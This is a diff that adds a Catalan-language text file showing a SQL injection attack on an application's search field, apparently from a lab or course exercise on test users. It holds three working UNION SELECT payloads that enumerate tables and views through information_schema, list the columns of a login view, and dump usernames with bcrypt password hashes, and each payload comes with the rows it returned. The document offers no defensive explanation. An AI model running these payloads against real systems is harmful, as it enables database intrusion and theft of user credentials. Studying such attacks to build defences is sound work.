@@ -1,0 +1,40 @@
+
+======================================================================
+1. Quines taules i vistes pot llegir el compte de l'app
+======================================================================
+Text que escriu l'atacant a la cerca:
+  zzz' UNION SELECT 0, table_name, 0, table_type FROM information_schema.tables WHERE table_schema = DATABASE() -- 
+
+   (0, 'v_app_cataleg', 0, 'VIEW')
+   (0, 'v_app_compres', 0, 'VIEW')
+   (0, 'v_app_login', 0, 'VIEW')
+   (0, 'v_app_metodes', 0, 'VIEW')
+   (0, 'v_app_missatges', 0, 'VIEW')
+   (0, 'v_app_missatges_rebuts', 0, 'VIEW')
+   (0, 'v_app_perfil', 0, 'VIEW')
+   (0, 'v_app_registre', 0, 'VIEW')
+   (0, 'v_perfil_usuaris', 0, 'VIEW')
+
+======================================================================
+2. Quines columnes té v_app_login
+======================================================================
+Text que escriu l'atacant a la cerca:
+  zzz' UNION SELECT ordinal_position, column_name, 0, data_type FROM information_schema.columns WHERE table_name = 'v_app_login' -- 
+
+   (1, 'id_usuari', 0, 'int')
+   (2, 'nom_usuari', 0, 'varchar')
+   (3, 'hash_contrasenya', 0, 'varchar')
+   (4, 'estat', 0, 'enum')
+   (5, 'rol', 0, 'varchar')
+
+======================================================================
+3. Noms d'usuari i hashos de contrasenya dels usuaris de prova
+======================================================================
+Text que escriu l'atacant a la cerca:
+  zzz' UNION SELECT id_usuari, nom_usuari, 0, hash_contrasenya FROM v_app_login WHERE hash_contrasenya LIKE '$2b$%' -- 
+
+   (1, 'santanaelena', 0, '$2b$12$k6HemaJvf4nSl.HuovOZduoQmAXY0MRVNe9dIXVg7FWVi6mG3DaOS')
+   (3, 'renatobartolome', 0, '$2b$12$vHIzqwVksvwge2t/IhaG8e0wAfTUBNOpNlTy1hSiwEn5i/u4Brd86')
+   (11, 'ojedajuan-jose', 0, '$2b$12$cNHgdb2sWYlNXVo/Wrg4vuozALqbaBOMoMOFwTgKKnI4PAvb/HgXW')
+   (13, 'jordiarranz', 0, '$2b$12$2.ra7E1esSADWMpo1AkDzeg4zgoBdfR9hZ9/34N/V4CeeQKpaK6ra')
+   (15, 'hroura', 0, '$2b$12$xQHDVVkNK9L/eJ5pxu6jrefv7InRAg5QcV/qD7O9T6Q6tLxkmLPOq')
